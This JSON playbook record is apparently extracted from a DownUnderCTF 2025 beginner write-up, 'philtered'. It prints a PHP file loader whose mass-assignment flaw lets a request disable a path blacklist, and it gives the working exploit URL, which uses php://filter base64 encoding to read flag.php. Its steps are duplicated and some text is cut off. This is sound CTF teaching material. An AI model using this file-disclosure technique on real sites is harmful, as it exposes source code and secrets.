@@ -1,0 +1,290 @@
+{
+  "id": "downunderctf-challenges-2025-public-24e1285c28df",
+  "technique_id": "TECH-CE01493DF3172EE6",
+  "name": "philtered",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "encoding",
+  "platform": "Challenges 2025 Public",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "PHP"
+  ],
+  "description": "Philtered ============ You're given a PHP-based website with a file loading mechanism. On the surface, it looks like it only serves safe static pages such as aboutus.txt and our-values.txt. But behind the scenes, there's a mass assignment vulnerability that allows you to override internal configuration defined in the Config class, as well as some sensitive paths like allow_unsafe",
+  "concept": "Philtered ============ You're given a PHP-based website with a file loading mechanism. On the surface, it looks like it only serves safe static pages such as aboutus.txt and our-values.txt. But behind the scenes, there's a mass assignment vulnerability that allows you to override internal configuration defined in the Config class, as well as some sensitive paths like allow_unsafe",
+  "objective": "Reproduce the documented solution for philtered and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Discovery",
+    "Exploiting",
+    "Exploiting (command 2)",
+    "Exploiting (command 3)"
+  ],
+  "flag_method": {
+    "method": "The write-up states: the flag is in `flag",
+    "location": "solution text",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "downunderctf/Challenges_2025_Public",
+    "url": "https://github.com/downunderctf/Challenges_2025_Public/blob/f423ae945ddb8370bbb4ca86c425dd8b9ed6a33b/beginner/philtered/solve/WRITEUP.md",
+    "author": "downunderctf",
+    "license": "not stated",
+    "path": "beginner/philtered/solve/WRITEUP.md",
+    "commit": "f423ae945ddb8370bbb4ca86c425dd8b9ed6a33b",
+    "retrieved_at": "2026-11-25T17:46:23.248106+00:00",
+    "content_sha256": "fc778b1a5815fe39b2297ad5e5098f1f38af46c292bf59406a5fdda7b97da3ee",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "d382fbb06247ca3ba35b5066a07d51d3db5df5380cf36e3345f9b110ccf4c235",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 0,
+      "passed": 0,
+      "failed": 0,
+      "skipped": 5,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/downunderctf/Challenges_2025_Public/blob/f423ae945ddb8370bbb4ca86c425dd8b9ed6a33b/beginner/philtered/solve/WRITEUP.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/downunderctf/Challenges_2025_Public/blob/f423ae945ddb8370bbb4ca86c425dd8b9ed6a33b/beginner/philtered/solve/WRITEUP.md"
+  ],
+  "source_repository": "downunderctf/Challenges_2025_Public",
+  "author": "downunderctf",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T17:46:23.248152+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "philtered",
+      "encoding",
+      "Challenges 2025 Public"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "discovery",
+      "phase": "recon",
+      "title": "Discovery",
+      "action": "You are given access to the source code (index.php), or it’s deployed at a URL like: Checking the code will show the following, (I have added comments to explain whats going on)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "// Simple Config class that seems to only hold 2 values\nclass Config {\n    public $path = 'information.txt';\n    public $data_folder = 'data/';\n}\n\n// A file loader class used to load files\nclass FileLoader {\n    public $config; // This will be set to the config object\n    public $allow_unsafe = false; // Not allowing unsafe which is used to determine if checks are performed against the user provided values.\n    public $blacklist = ['php', 'filter', 'flag', '..', 'etc', '/', '\\\\']; // Can't use any of these words in the path\n\n    public function __construct() {\n        $this->config = new Config();\n    }\n\n    public function contains_blacklisted_term($value) {\n        // If its not allow_unsdafe then confirmt hat the data is good.\n        if (!$this->allow_unsafe) {\n            foreach ($this->blacklist as $term) {\n                if (stripos($value, $term) !== false) {\n                    return true;    \n                }\n            }\n        }\n        return false;\n    }\n\n    // Allows config etc changes with arrays, kinda like what prototype pollution might do, but less \"deep\" in the tree\n    public function assign_props($input) {\n        foreach ($input as $key => $value) {\n            if (is_array($value) && isset($this->$key)) {\n                foreach ($value as $subKey => $subValue) {\n                    if (property_exists($this->$key, $subKey)) {\n                        // Checks if the properly exists, and if it does then checks if its all good before setting it to the value\n                        if ($this->contains_blacklisted_term($subValue)) {\n                            $subValue = 'philtered.txt';\n                        }\n                        $this->$key->$subKey = $subValue;\n                    }\n                }\n            } else if (property_exists($this, $key)) {\n                // The blacklisted term needs to be checked for the current Class as well\n                if ($this->contains_blacklisted_term($value)) {\n                    $value = 'philtered.txt';\n                }\n                $this->$key = $value;\n            }\n        }\n    }\n\n    public function load() {\n        $path = $this->config->path;\n        if (!$this->allow_unsafe) {\n            $path = $this->config->data_folder . $path;\n        }\n        return @file_get_contents($path);\n    }\n}",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploiting",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploiting",
+      "phase": "exploitation",
+      "title": "Exploiting",
+      "action": "There is a flag.php file, but does not contain HTML that will be rendered out on the page, instead it just contains a variable definition. Checking the code, there are some interesting bits of code: Allows you to override any public property in the FileLoader or nested Config class. Checking the code, there is a blacklist for dangerous words that we will need to read the flag.php file: However, this is only applied if allow_unsafe is false. The class has this: If you override this via the mass a",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "$loader->assign_props($_GET); // Sets props, kinda like assigning a bunch of values for classes",
+      "language": "php",
+      "tool": "",
+      "expected": "['php', 'filter', 'flag', '..', 'etc', '/', '\\']",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploiting-command-2",
+      "phase": "exploitation",
+      "title": "Exploiting (command 2)",
+      "action": "There is a flag.php file, but does not contain HTML that will be rendered out on the page, instead it just contains a variable definition. Checking the code, there are some interesting bits of code: Allows you to override any public property in the FileLoader or nested Config class. Checking the code, there is a blacklist for dangerous words that we will need to read the flag.php file: However, this is only applied if allow_unsafe is false. The class has this: If you override this via the mass a",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "public $allow_unsafe = false;",
+      "language": "php",
+      "tool": "",
+      "expected": "['php', 'filter', 'flag', '..', 'etc', '/', '\\']",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploiting-command-3",
+      "phase": "exploitation",
+      "title": "Exploiting (command 3)",
+      "action": "There is a flag.php file, but does not contain HTML that will be rendered out on the page, instead it just contains a variable definition. Checking the code, there are some interesting bits of code: Allows you to override any public property in the FileLoader or nested Config class. Checking the code, there is a blacklist for dangerous words that we will need to read the flag.php file: However, this is only applied if allow_unsafe is false. The class has this: If you override this via the mass a",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "php://filter/convert.base64-encode/resource=...",
+      "language": "php",
+      "tool": "",
+      "expected": "['php', 'filter', 'flag', '..', 'etc', '/', '\\']",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "Since the flag is in flag.php, it can be just encoded and printed: This sets: allow_unsafe = 1 — disables blacklist data_folder = php://filter/convert.base64-encode/resource= path = flag.php So the final read is: Which returns the base64-encoded contents of flag.php. The flag can then be base64 decoded.\n\nDocumented artifact:\nhttp://localhost/index.php?allow_unsafe=1&config[data_folder]=php://filter/convert.base64-encode/resource=&config[path]=flag.php",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "returns the base64-encoded contents of flag.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-command-2",
+      "phase": "exploitation",
+      "title": "Exploit (command 2)",
+      "action": "Since the flag is in flag.php, it can be just encoded and printed: This sets: allow_unsafe = 1 — disables blacklist data_folder = php://filter/convert.base64-encode/resource= path = flag.php So the final read is: Which returns the base64-encoded contents of flag.php. The flag can then be base64 decoded.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "file_get_contents('php://filter/convert.base64-encode/resource=flag.php');",
+      "language": "php",
+      "tool": "",
+      "expected": "returns the base64-encoded contents of flag.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "discovery",
+      "phase": "recon",
+      "title": "Discovery",
+      "action": "You are given access to the source code (index.php), or it’s deployed at a URL like: Checking the code will show the following, (I have added comments to explain whats going on)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "// Simple Config class that seems to only hold 2 values\nclass Config {\n    public $path = 'information.txt';\n    public $data_folder = 'data/';\n}\n\n// A file loader class used to load files\nclass FileLoader {\n    public $config; // This will be set to the config object\n    public $allow_unsafe = false; // Not allowing unsafe which is used to determine if checks are performed against the user provided values.\n    public $blacklist = ['php', 'filter', 'flag', '..', 'etc', '/', '\\\\']; // Can't use any of these words in the path\n\n    public function __construct() {\n        $this->config = new Config();\n    }\n\n    public function contains_blacklisted_term($value) {\n        // If its not allow_unsdafe then confirmt hat the data is good.\n        if (!$this->allow_unsafe) {\n            foreach ($this->blacklist as $term) {\n                if (stripos($value, $term) !== false) {\n                    return true;    \n                }\n            }\n        }\n        return false;\n    }\n\n    // Allows config etc changes with arrays, kinda like what prototype pollution might do, but less \"deep\" in the tree\n    public function assign_props($input) {\n        foreach ($input as $key => $value) {\n            if (is_array($value) && isset($this->$key)) {\n                foreach ($value as $subKey => $subValue) {\n                    if (property_exists($this->$key, $subKey)) {\n                        // Checks if the properly exists, and if it does then checks if its all good before setting it to the value\n                        if ($this->contains_blacklisted_term($subValue)) {\n                            $subValue = 'philtered.txt';\n                        }\n                        $this->$key->$subKey = $subValue;\n                    }\n                }\n            } else if (property_exists($this, $key)) {\n                // The blacklisted term needs to be checked for the current Class as well\n                if ($this->contains_blacklisted_term($value)) {\n                    $value = 'philtered.txt';\n                }\n                $this->$key = $value;\n            }\n        }\n    }\n\n    public function load() {\n        $path = $this->config->path;\n        if (!$this->allow_unsafe) {\n            $path = $this->config->data_folder . $path;\n        }\n        return @file_get_contents($path);\n    }\n}",
+      "language": "php",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploiting",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploiting",
+      "phase": "exploitation",
+      "title": "Exploiting",
+      "action": "There is a flag.php file, but does not contain HTML that will be rendered out on the page, instead it just contains a variable definition. Checking the code, there are some interesting bits of code: Allows you to override any public property in the FileLoader or nested Config class. Checking the code, there is a blacklist for dangerous words that we will need to read the flag.php file: However, this is only applied if allow_unsafe is false. The class has this: If you override this via the mass a",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "$loader->assign_props($_GET); // Sets props, kinda like assigning a bunch of values for classes",
+      "language": "php",
+      "tool": "",
+      "expected": "['php', 'filter', 'flag', '..', 'etc', '/', '\\']",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploiting-command-2",
+      "phase": "exploitation",
+      "title": "Exploiting (command 2)",
+      "action": "There is a flag.php file, but does not contain HTML that will be rendered out on the page, instead it just contains a variable definition. Checking the code, there are some interesting bits of code: Allows you to override any public property in the FileLoader or nested Config class. Checking the code, there is a blacklist for dangerous words that we will need to read the flag.php file: However, this is only applied if allow_unsafe is false. The class has this: If you override this via the mass a",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "public $allow_unsafe = false;",
+      "language": "php",
+      "tool": "",
+      "expected": "['php', 'filter', 'flag', '..', 'etc', '/', '\\']",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploiting-command-3",
+      "phase": "exploitation",
+      "title": "Exploiting (command 3)",
+      "action": "There is a flag.php file, but does not contain HTML that will be rendered out on the page, instead it just contains a variable definition. Checking the code, there are some interesting bits of code: Allows you to override any public property in the FileLoader or nested Config class. Checking the code, there is a blacklist for dangerous words that we will need to read the flag.php file: However, this is only applied if allow_unsafe is false. The class has this: If you override this via the mass a",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "php://filter/convert.base64-encode/resource=...",
+      "language": "php",
+      "tool": "",
+      "expected": "['php', 'filter', 'flag', '..', 'etc', '/', '\\']",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "Since the flag is in flag.php, it can be just encoded and printed: This sets: allow_unsafe = 1 — disables blacklist data_folder = php://filter/convert.base64-encode/resource= path = flag.php So the final read is: Which returns the base64-encoded contents of flag.php. The flag can then be base64 decoded.\n\nDocumented artifact:\nhttp://localhost/index.php?allow_unsafe=1&config[data_folder]=php://filter/convert.base64-encode/resource=&config[path]=flag.php",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "returns the base64-encoded contents of flag.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-command-2",
+      "phase": "exploitation",
+      "title": "Exploit (command 2)",
+      "action": "Since the flag is in flag.php, it can be just encoded and printed: This sets: allow_unsafe = 1 — disables blacklist data_folder = php://filter/convert.base64-encode/resource= path = flag.php So the final read is: Which returns the base64-encoded contents of flag.php. The flag can then be base64 decoded.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "file_get_contents('php://filter/convert.base64-encode/resource=flag.php');",
+      "language": "php",
+      "tool": "",
+      "expected": "returns the base64-encoded contents of flag.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T17:46:23.443721+00:00",
+  "updated_at": "2026-11-25T17:46:23.443737+00:00"
+}
